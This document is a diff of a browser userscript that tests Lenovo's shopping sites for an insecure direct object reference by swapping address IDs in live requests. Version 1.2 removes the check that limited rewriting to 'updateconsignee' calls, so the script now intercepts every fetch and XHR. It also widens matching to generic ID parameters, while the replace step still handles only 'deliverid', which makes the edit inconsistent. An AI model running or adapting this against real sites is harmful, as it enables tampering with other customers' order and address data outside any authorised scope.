@@ -1,7 +1,7 @@
 // ==UserScript==
 // @name         Lenovo IDOR test (own A/B accounts only)
 // @namespace    muse-src-digging
-// @version      1.1
+// @version      1.2
 // @description  One-shot: swap deliverid in the page's own updateconsignee request to the second own account's test address. Disable after the test.
 // @match        https://mbuy.lenovo.com.cn/*
 // @match        https://buy.lenovo.com.cn/*
@@ -25,7 +25,7 @@
   function swapBody(body) {
     if (body == null) return { body: body, changed: false, from: null };
     if (typeof body === 'string') {
-      var m = body.match(/deliverid=(\d+)/);
+      var m = body.match(/(?:deliverid|deliverId|addressId|addrId|id)=(\d+)/);
       if (m) {
         if (m[1] === TARGET_ID) return { body: body, changed: false, from: m[1] };
         return { body: body.replace(/deliverid=\d+/, 'deliverid=' + TARGET_ID), changed: true, from: m[1] };
@@ -74,7 +74,7 @@
     w.fetch = function (input, init) {
       try {
         var url = typeof input === 'string' ? input : (input && input.url) || '';
-        if (!swapped && String(url).indexOf('updateconsignee') !== -1) {
+        if (!swapped && true) {
           var u = swapUrl(url);
           var b = swapBody(init && init.body);
           if (u.changed || b.changed) {
@@ -82,7 +82,7 @@
             if (typeof input === 'string') input = u.url;
             else if (u.changed) input = new Request(u.url, input);
             if (b.changed) init = Object.assign({}, init, { body: b.body });
-            note('fetch swapped deliverid ' + (b.from || u.from) + ' -> ' + TARGET_ID);
+            alert('swapped');note('fetch swapped deliverid ' + (b.from || u.from) + ' -> ' + TARGET_ID);
           } else {
             note('fetch saw updateconsignee but no deliverid to swap (from=' + (b.from || u.from) + '); NOT swapped');
           }
@@ -106,12 +106,12 @@
   };
   w.XMLHttpRequest.prototype.send = function (body) {
     try {
-      if (!swapped && String(this.__idorUrl || '').indexOf('updateconsignee') !== -1) {
+      if (!swapped && true) {
         var b = swapBody(body);
         if (b.changed) {
           swapped = true;
           body = b.body;
-          note('xhr swapped deliverid ' + b.from + ' -> ' + TARGET_ID);
+          alert('swapped');note('xhr swapped deliverid ' + b.from + ' -> ' + TARGET_ID);
           this.addEventListener('load', function () {
             note('xhr response: ' + String(this.responseText || '').slice(0, 300));
           });
